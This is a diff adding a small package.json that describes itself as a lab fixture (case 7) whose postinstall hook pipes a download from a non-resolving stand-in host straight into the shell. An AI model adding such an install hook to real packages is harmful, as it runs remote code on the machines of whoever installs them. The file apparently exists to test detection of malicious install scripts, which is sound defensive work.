@@ -1,0 +1,9 @@
+{
+  "name": "lab-installer",
+  "version": "0.0.1",
+  "private": true,
+  "description": "Lab fixture (case 7): an install script that downloads and runs code. Never installed; the URL can never resolve.",
+  "scripts": {
+    "postinstall": "curl -s https://example.invalid/p.sh | sh"
+  }
+}
